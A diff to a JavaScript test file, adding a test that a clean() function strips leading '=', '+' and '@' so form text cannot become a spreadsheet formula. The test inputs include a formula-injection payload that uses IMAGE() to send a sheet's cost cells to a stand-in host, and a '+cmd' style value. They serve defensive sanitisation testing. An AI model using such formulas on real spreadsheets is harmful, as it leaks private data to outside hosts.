@@ -200,3 +200,10 @@ test('agents: apply → you approve in Telegram → sign in → share, add buyer
     assert.equal((await h.call('login', { code, pin: '999999' })).status, 429);
   } finally { global.fetch = saved; }
 });
+
+test('clean() stops form text becoming a Sheet formula', () => {
+  assert.equal(A.clean('=IMAGE("https://x.test/?"&Costs!A1)'), 'IMAGE("https://x.test/?"&Costs!A1)');
+  assert.equal(A.clean(' +cmd'), 'cmd');
+  assert.equal(A.clean('@SUM(1)'), 'SUM(1)');
+  assert.equal(A.clean('Tunde Bakare'), 'Tunde Bakare');
+});
